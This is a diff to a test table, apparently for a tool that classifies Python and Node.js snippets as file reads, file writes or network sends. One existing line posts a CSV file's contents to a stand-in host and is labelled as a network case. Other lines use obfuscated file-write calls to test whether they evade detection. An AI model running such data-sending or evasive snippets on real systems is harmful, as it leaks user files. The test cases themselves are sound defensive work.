@@ -61,6 +61,8 @@ SAYS = [
     (py("f = open\nf('a.csv', 'w').write('')"), CAN), (py("import requests as r\nr.post('https://x.invalid', data=open('a.csv'))"), NET),
     (py("import pandas as pd\nprint(pd.read_csv('a.csv').to_string())"), "Read a.csv and run a calculation"),
     (py("from pathlib import Path\nprint(Path('a.csv').read_text().replace('a', 'b'))"), "Read a.csv and run a calculation"),
+    (py("class A:\n    def save(self):\n        return 1\nA().save()\nprint(open('a.csv').read())"), "Read a.csv and run a calculation"),
+    (py("from pathlib import Path\nclass A:\n    def write_text(self): pass\nfor p in [Path('a.csv')]:\n    p.write_text('')"), CAN),
     # JavaScript
     ("node -e \"const {writeFileSync:w}=require('fs'); w('a.csv','x')\"", CAN), ("node -e \"require('fs')['write'+'FileSync']('a.csv','x')\"", CAN),
     ("node -e \"console.log(require('fs').readFileSync('a.csv','utf8'))\"", "Read a.csv and run a calculation"),
